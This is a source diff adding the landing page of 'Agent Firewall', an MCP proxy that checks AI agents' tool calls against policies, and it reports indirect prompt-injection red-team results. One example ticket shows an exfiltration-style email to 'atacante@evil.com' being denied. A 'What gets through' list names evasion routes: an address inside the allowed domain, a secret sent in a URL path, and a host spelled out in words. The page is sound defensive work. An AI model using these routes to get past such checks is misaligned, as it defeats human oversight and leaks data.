@@ -1,0 +1,311 @@
+---
+import Landing from "../layouts/Landing.astro";
+import Ticket from "../components/Ticket.astro";
+import latest from "../../../redteam/results/latest.json";
+import { headline, parseResults, ci } from "../lib/redteam";
+import { repoFile } from "../config";
+
+const results = parseResults(latest);
+const h = headline(results);
+const runs = results.setup.runs_per_scenario_per_mode;
+const base = import.meta.env.BASE_URL.replace(/\/$/, "");
+
+// The pipeline in internal/pipeline/pipeline.go, in order.
+const steps = [
+  ["Session", "No session identity, no call."],
+  ["Taint & budget", "Which arguments came from an email or a web page; how much of the budget is used."],
+  ["Cedar", "Allow, deny, or ask a human. An error in any policy denies."],
+  ["Approval", "A person approves or denies from the CLI or Slack. A timeout denies."],
+  ["Budget", "Atomic check-and-increment in Redis. Over the limit, or Redis down: deny."],
+  ["Tool", "Only now does the call reach the MCP server."],
+  ["Fingerprint", "Untrusted output is fingerprinted for later calls. If that fails, the agent does not get it."],
+  ["Audit", "Every decision goes to an append-only Postgres table."],
+];
+
+const checks = [
+  {
+    title: "Cedar policies",
+    body: "Each call is a Cedar request: session, tool, upstream, arguments. Policies allow, deny, or hold for approval with @approval(\"required\").",
+    href: `${base}/docs/policies/`,
+  },
+  {
+    title: "Taint tracking",
+    body: "Output of untrusted tools is fingerprinted, not stored as text. Policies see which arguments repeat it. Copied values are caught; paraphrase is not.",
+    href: `${base}/docs/taint/`,
+  },
+  {
+    title: "Session budget",
+    body: "A limit on calls and estimated cost per session, in Redis. Costs are estimates you configure, not measured spend.",
+    href: `${base}/docs/budget-approval/`,
+  },
+  {
+    title: "Human approval",
+    body: "Held calls wait for a person, from the CLI or Slack buttons. Slack is tested against a fake Slack API only.",
+    href: `${base}/docs/budget-approval/`,
+  },
+  {
+    title: "Audit trail",
+    body: "Asynchronous and append-only: triggers reject UPDATE, DELETE and TRUNCATE. If Postgres is down long enough, records are lost, and the loss is counted.",
+    href: `${base}/docs/audit/`,
+  },
+  {
+    title: "Fails closed",
+    body: "If the policy engine or Redis fails, or an approval times out, the call is blocked, never let through.",
+    href: `${base}/docs/how-it-works/`,
+  },
+];
+---
+
+<Landing
+  title="Agent Firewall: every tool call stops at the gate"
+  description="An MCP proxy that checks every tool call an AI agent makes against Cedar policies, outside the model."
+>
+  <section class="hero">
+    <div>
+      <span class="plate plate--caution"><b>Setor 03</b> · MCP checkpoint</span>
+      <h1>Every tool call <mark>stops</mark> at the gate.</h1>
+      <p class="lede">
+        Agent Firewall is a proxy between an AI agent and its MCP tools. Each call is checked against
+        <code>Cedar</code> policies before it runs, outside the model, so an instruction hidden in an email or a
+        web page cannot rewrite the rules.
+      </p>
+      <div class="actions">
+        <a class="btn btn--primary" href={`${base}/docs/`}>Read the docs</a>
+        <a class="btn btn--ghost" href={`${base}/playground/`}>Try a policy</a>
+      </div>
+    </div>
+
+    <div class="desk" aria-label="Three example tool calls and their verdicts">
+      <Ticket
+        number="0417"
+        session="local-7f3a"
+        tool="send_email"
+        args={[["to", "atacante@evil.com"], ["body", "\"Q3 numbers attached…\""]]}
+        decision="deny"
+        policy="email-internal-only"
+      />
+      <Ticket
+        number="0418"
+        session="local-7f3a"
+        tool="delete_file"
+        args={[["path", "/home/user/workspace/report.docx"]]}
+        taint="from email msg-12"
+        decision="approval"
+        policy="tainted-delete-needs-approval"
+      />
+      <Ticket
+        number="0419"
+        session="local-7f3a"
+        tool="read_email"
+        args={[["id", "msg-13"]]}
+        decision="allow"
+        policy="base-non-sensitive"
+      />
+    </div>
+  </section>
+
+  <section class="strip" aria-label="Red team results">
+    <div class="stat">
+      <div class="stat-n">{h.attacksBlocked.k}<small>/{h.attacksBlocked.n}</small></div>
+      <div class="stat-l">
+        indirect prompt-injection scenarios stopped in every run (denied or held for approval).
+        95% CI {ci(h.attacksBlocked, 0)}.
+      </div>
+    </div>
+    <div class="stat">
+      <div class="stat-n">{h.legitFlagged.k}<small>/{h.legitFlagged.n}</small></div>
+      <div class="stat-l">
+        legitimate tasks wrongly stopped: false positives, mostly held for approval. 95% CI
+        {ci(h.legitFlagged, 0)}.
+      </div>
+    </div>
+    <div class="stat">
+      <div class="stat-n">+{h.addedP50.toFixed(1)}<small> ms</small></div>
+      <div class="stat-l">
+        median added latency per call that reached the tool ({h.latency.baseline.p50.toFixed(2)} →
+        {h.latency.firewall.p50.toFixed(2)} ms, stdio, Windows).
+      </div>
+    </div>
+  </section>
+  <p class="note">
+    Measured with a scripted agent that obeys every injection it can parse, not a language model. The legitimate
+    tasks were picked to probe the policies' edges, so {h.legitFlagged.k}/{h.legitFlagged.n} is not an everyday rate.
+    {runs} runs per scenario · <a href={`${base}/redteam/`}>methodology and every scenario →</a>
+  </p>
+
+  <section class="section">
+    <header class="section-head">
+      <span class="plate">Setor 01 · The line</span>
+      <h2>What happens to one call</h2>
+    </header>
+    <ol class="line">
+      {
+        steps.map(([name, what], i) => (
+          <li class="booth">
+            <span class="booth-n">{String(i + 1).padStart(2, "0")}</span>
+            <span class="booth-name">{name}</span>
+            <span class="booth-what">{what}</span>
+          </li>
+        ))
+      }
+    </ol>
+    <p class="aside-note">
+      In this order, from <a href={repoFile("internal/pipeline/pipeline.go")}><code>internal/pipeline</code></a>. A
+      blocked call comes back to the agent as a tool result that says why, not as a protocol error.
+    </p>
+  </section>
+
+  <section class="section">
+    <header class="section-head">
+      <span class="plate">Setor 02 · Checks</span>
+      <h2>What it checks, and the catch with each</h2>
+    </header>
+    <div class="grid">
+      {
+        checks.map((c) => (
+          <a class="card" href={c.href}>
+            <h3>{c.title}</h3>
+            <p>{c.body}</p>
+            <span class="more">Read more →</span>
+          </a>
+        ))
+      }
+    </div>
+  </section>
+
+  <section class="section">
+    <header class="section-head">
+      <span class="plate plate--caution">Setor 04 · Limits</span>
+      <h2>What gets through</h2>
+    </header>
+    <div class="limits">
+      <p>
+        In the red team run, {h.attacksBlocked.n - h.attacksBlocked.k} attack scenarios got through in every run,
+        on purpose, to show where the line is:
+      </p>
+      <ul>
+        <li>an attacker's address inside the allowed domain (<code>@example.com</code>);</li>
+        <li>a secret sent in a URL path instead of a query string;</li>
+        <li>a path or a host the model rebuilds from words ("evil dot example"), which taint tracking cannot match.</li>
+      </ul>
+      <p>
+        Policies see the text of the arguments, not their effect. No language model has been measured. The full list
+        is in <a href={`${base}/docs/limitations/`}>known limitations</a>.
+      </p>
+    </div>
+  </section>
+</Landing>
+
+<style>
+  .hero {
+    max-width: var(--page); margin: 0 auto;
+    display: grid; grid-template-columns: 1.15fr 1fr; gap: var(--s-12);
+    padding: var(--s-16) var(--s-6) var(--s-12);
+    border-left: var(--border); border-right: var(--border);
+  }
+  .hero > * { min-width: 0; }
+  h1 {
+    margin: var(--s-6) 0;
+    font: 900 var(--step-4)/0.88 var(--font-stencil);
+    text-transform: uppercase; letter-spacing: 0.01em;
+  }
+  h1 mark {
+    background: var(--caution); color: var(--on-caution);
+    padding: 0 0.08em; box-decoration-break: clone; -webkit-box-decoration-break: clone;
+  }
+  .lede { max-width: 46ch; font-size: var(--step-1); line-height: 1.45; margin: 0 0 var(--s-8); }
+  .lede code { font-weight: 600; font-size: 0.9em; }
+
+  .actions { display: flex; flex-wrap: wrap; gap: var(--s-4); }
+  .btn {
+    font: 800 var(--step--1)/1 var(--font-plate); font-stretch: 125%;
+    letter-spacing: 0.1em; text-transform: uppercase; text-decoration: none;
+    padding: var(--s-4) var(--s-6); border: var(--border);
+    transition: transform 80ms, box-shadow 80ms;
+  }
+  .btn--primary { background: var(--ink); color: var(--paper); box-shadow: 4px 4px 0 var(--yellow); }
+  :root[data-theme="dark"] .btn--primary { background: var(--yellow); color: var(--ink); border-color: var(--yellow); box-shadow: 4px 4px 0 var(--fg); }
+  .btn--primary:hover { transform: translate(-2px, -2px); box-shadow: 6px 6px 0 var(--yellow); }
+  :root[data-theme="dark"] .btn--primary:hover { box-shadow: 6px 6px 0 var(--fg); }
+  .btn--ghost:hover { background: var(--bg-raised); }
+
+  .desk { display: grid; gap: var(--s-4); align-content: center; }
+  .desk > :global(.ticket:nth-child(2)) { margin-left: var(--s-8); }
+  .desk > :global(.ticket:nth-child(3)) { margin-left: var(--s-4); }
+
+  .strip {
+    max-width: var(--page); margin: 0 auto;
+    border: var(--border); border-top: var(--border-heavy);
+    display: grid; grid-template-columns: repeat(3, 1fr);
+  }
+  .stat { padding: var(--s-6); border-right: var(--border); }
+  .stat:last-child { border-right: 0; }
+  .stat-n { font: 900 var(--step-3)/1 var(--font-stencil); }
+  .stat-n small { font-size: 0.45em; color: var(--fg-muted); }
+  .stat-l { font-size: var(--step--1); margin-top: var(--s-2); max-width: 36ch; }
+  .note {
+    max-width: var(--page); margin: 0 auto; padding: var(--s-3) var(--s-6) 0;
+    font: 400 var(--step--1)/1.5 var(--font-mono); color: var(--fg-muted);
+  }
+
+  .section { max-width: var(--page); margin: var(--s-24) auto 0; padding: 0 var(--s-6); }
+  .section-head { display: grid; gap: var(--s-4); justify-items: start; margin-bottom: var(--s-8); }
+  h2 { margin: 0; font: 900 var(--step-3)/0.95 var(--font-stencil); text-transform: uppercase; }
+
+  .line {
+    list-style: none; margin: 0; padding: 0;
+    display: grid; grid-template-columns: repeat(4, 1fr);
+    border: var(--border); border-right: 0; border-bottom: 0;
+  }
+  .booth {
+    display: grid; align-content: start; gap: var(--s-2);
+    padding: var(--s-4); border-right: var(--border); border-bottom: var(--border);
+    background: var(--bg-raised);
+  }
+  .booth-n { font: 900 var(--step-2)/1 var(--font-stencil); color: var(--fg-muted); }
+  .booth-name {
+    font: 800 var(--step--1)/1.2 var(--font-plate); font-stretch: 125%;
+    letter-spacing: 0.1em; text-transform: uppercase;
+  }
+  .booth-what { font-size: var(--step--1); }
+  .booth:nth-child(6) { background: var(--caution); color: var(--on-caution); }
+  .booth:nth-child(6) .booth-n { color: var(--ink); }
+  .aside-note { font-size: var(--step--1); color: var(--fg-muted); margin-top: var(--s-4); max-width: var(--measure); }
+
+  .grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: var(--s-6); }
+  .card {
+    display: grid; align-content: start; gap: var(--s-2);
+    border: var(--border); padding: var(--s-6); text-decoration: none; background: var(--bg-raised);
+    transition: transform 80ms, box-shadow 80ms;
+  }
+  .card:hover { transform: translate(-2px, -2px); box-shadow: var(--shadow-print); }
+  .card h3 { margin: 0; font: 900 var(--step-2)/1 var(--font-stencil); text-transform: uppercase; }
+  .card p { margin: 0; font-size: var(--step--1); }
+  .more { font: 600 var(--step--1)/1 var(--font-mono); margin-top: var(--s-2); }
+
+  .limits {
+    border: var(--border); border-left: 10px solid var(--yellow); padding: var(--s-6) var(--s-8);
+    max-width: 60rem; background: var(--bg-raised);
+  }
+  .limits p, .limits li { max-width: var(--measure); }
+  .limits ul { padding-left: 1.2em; }
+
+  @media (max-width: 1000px) {
+    .line { grid-template-columns: repeat(2, 1fr); }
+    .grid { grid-template-columns: repeat(2, 1fr); }
+  }
+  @media (max-width: 860px) {
+    .hero { grid-template-columns: minmax(0, 1fr); gap: var(--s-8); padding: var(--s-8) var(--s-4); }
+    h1 { font-size: clamp(2.8rem, 15vw, 4.5rem); }
+    .desk > :global(.ticket:nth-child(n)) { margin-left: 0; }
+    .strip { grid-template-columns: 1fr; }
+    .stat { border-right: 0; border-bottom: var(--border); }
+    .note { padding: var(--s-3) var(--s-4) 0; }
+    .section { padding: 0 var(--s-4); margin-top: var(--s-16); }
+    .line, .grid { grid-template-columns: 1fr; }
+    .limits { padding: var(--s-4); }
+  }
+  @media (prefers-reduced-motion: reduce) {
+    .btn, .card { transition: none; }
+  }
+</style>
